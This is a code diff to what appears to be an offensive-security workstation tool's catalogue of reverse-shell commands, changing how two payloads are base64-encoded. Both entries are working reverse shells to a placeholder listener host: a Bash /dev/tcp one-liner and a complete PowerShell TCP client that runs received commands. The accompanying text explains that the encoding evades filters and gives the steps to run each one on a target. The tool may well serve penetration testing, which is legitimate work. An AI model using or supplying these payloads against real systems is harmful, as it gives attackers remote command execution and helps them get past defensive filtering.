@@ -97,7 +97,7 @@ const reverseShell: WorkstationItem = {
     {
       id: "bash-b64",
       label: "Bash (base64-wrapped)",
-      command: "echo -n 'bash -i >& /dev/tcp/{LHOST}/{LPORT} 0>&1' | base64 -w 0",
+      command: "echo -n 'bash -i >& /dev/tcp/{LHOST}/{LPORT} 0>&1' | base64 | tr -d '\\n'",
       explain:
         "Run on YOUR box (tokens resolved) to print a base64 blob, then on the target: echo <blob> | base64 -d | bash. Slips past filters that block the plain command.",
     },
@@ -143,7 +143,7 @@ const reverseShell: WorkstationItem = {
       id: "powershell-b64",
       label: "PowerShell (base64 launcher)",
       command:
-        "echo -n \"powershell -nop -w hidden -c \\\"\\$c=New-Object Net.Sockets.TCPClient('{LHOST}',{LPORT});\\$s=\\$c.GetStream();[byte[]]\\$b=0..65535|%{0};while((\\$i=\\$s.Read(\\$b,0,\\$b.Length)) -ne 0){\\$d=(New-Object Text.ASCIIEncoding).GetString(\\$b,0,\\$i);\\$r=(iex \\$d 2>&1|Out-String);\\$r2=\\$r+'PS '+\\$pwd.Path+'> ';\\$sb=([text.encoding]::ASCII).GetBytes(\\$r2);\\$s.Write(\\$sb,0,\\$sb.Length);\\$s.Flush()};\\$c.Close()\\\"\" | iconv -f UTF-8 -t UTF-16LE | base64 -w 0",
+        "echo -n \"powershell -nop -w hidden -c \\\"\\$c=New-Object Net.Sockets.TCPClient('{LHOST}',{LPORT});\\$s=\\$c.GetStream();[byte[]]\\$b=0..65535|%{0};while((\\$i=\\$s.Read(\\$b,0,\\$b.Length)) -ne 0){\\$d=(New-Object Text.ASCIIEncoding).GetString(\\$b,0,\\$i);\\$r=(iex \\$d 2>&1|Out-String);\\$r2=\\$r+'PS '+\\$pwd.Path+'> ';\\$sb=([text.encoding]::ASCII).GetBytes(\\$r2);\\$s.Write(\\$sb,0,\\$sb.Length);\\$s.Flush()};\\$c.Close()\\\"\" | iconv -f UTF-8 -t UTF-16LE | base64 | tr -d '\\n'",
       explain:
         "Run on YOUR box: prints a base64 blob (tokens resolved). On the target run: powershell -enc <blob>. Survives quoting that breaks the plain one-liner.",
     },
